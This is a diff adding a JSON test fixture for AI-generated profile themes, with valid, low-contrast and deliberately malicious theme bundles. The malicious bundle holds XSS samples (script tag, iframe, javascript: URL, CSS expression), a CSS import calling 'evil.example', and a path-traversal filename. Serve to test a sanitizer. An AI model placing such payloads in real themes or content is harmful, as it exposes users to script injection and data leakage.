@@ -1,0 +1,71 @@
+{
+  "description": "AI-assisted customization fixtures covering external AI spec prompts, valid AI output bundles, malicious XSS/CSS AI bundles, and low-contrast AI bundles for WCAG AA guard verification.",
+  "promptExample": "Crie um tema retrô em 3 colunas com cartões translúcidos em verde sálvia suave, contraste legível no modo claro e escuro, e bloco de destaques de leitura.",
+  "systemSpecKeywords": [
+    "--profile-bg",
+    "--profile-surface",
+    "--profile-glass-blur",
+    "--profile-text",
+    ".mangaba-profile-root",
+    "schemaVersion",
+    "WCAG AA"
+  ],
+  "validAiBundle": {
+    "summary": "Tema translúcido sálvia suave com janela em 3 colunas e contraste AA garantido.",
+    "themePatch": {
+      "accent": "#4e7454",
+      "mode": "light",
+      "radius": "sm",
+      "font": "sans",
+      "background": {
+        "type": "color",
+        "value": "#eef4ec",
+        "image": null,
+        "overlay": 0.45,
+        "blur": 6
+      }
+    },
+    "cssTheme": {
+      "filename": "ai-sage-glass.css",
+      "content": ".mangaba-profile-root { --profile-surface: rgba(255, 255, 255, 0.88); --profile-text: #1c241d; --profile-accent: #4e7454; --profile-glass-blur: 8px; }\n.mangaba-profile-root .profile-card { border: 1px solid #b5c3b6; background: var(--profile-surface); backdrop-filter: blur(var(--profile-glass-blur)); }"
+    },
+    "layoutFilename": "miel-3col.json"
+  },
+  "maliciousAiBundle": {
+    "summary": "Malicious AI response attempting script injection, CSS expression, and insecure HTTP.",
+    "themePatch": {
+      "accent": "#d17a5f",
+      "mode": "light",
+      "background": {
+        "type": "image",
+        "value": "#ffffff",
+        "image": "http://evil.example/bg.png",
+        "overlay": 0.2,
+        "blur": 0
+      }
+    },
+    "cssTheme": {
+      "filename": "../../evil.css",
+      "content": "@import url(\"http://evil.example/leak.css\");\nbody { display: none !important; }\n.mangaba-profile-root { width: expression(window.__xss=1); background: url(javascript:alert(1)); }"
+    },
+    "aboutMarkdown": "<script>window.__xss=77</script><iframe src=\"https://evil.example\"></iframe>[unsafe](http://evil.example)"
+  },
+  "lowContrastAiBundle": {
+    "summary": "Low-contrast AI theme that triggers persistent non-blocking WCAG AA edit warning until overlay/surface is adjusted.",
+    "themePatch": {
+      "accent": "#f5f5f5",
+      "mode": "light",
+      "background": {
+        "type": "image",
+        "value": "#ffffff",
+        "image": "/mock-covers/bright-bg.png",
+        "overlay": 0.0,
+        "blur": 0
+      }
+    },
+    "cssTheme": {
+      "filename": "ai-low-contrast.css",
+      "content": ".mangaba-profile-root { --profile-surface: rgba(255, 255, 255, 0.15); --profile-text: #d4d4d8; }"
+    }
+  }
+}
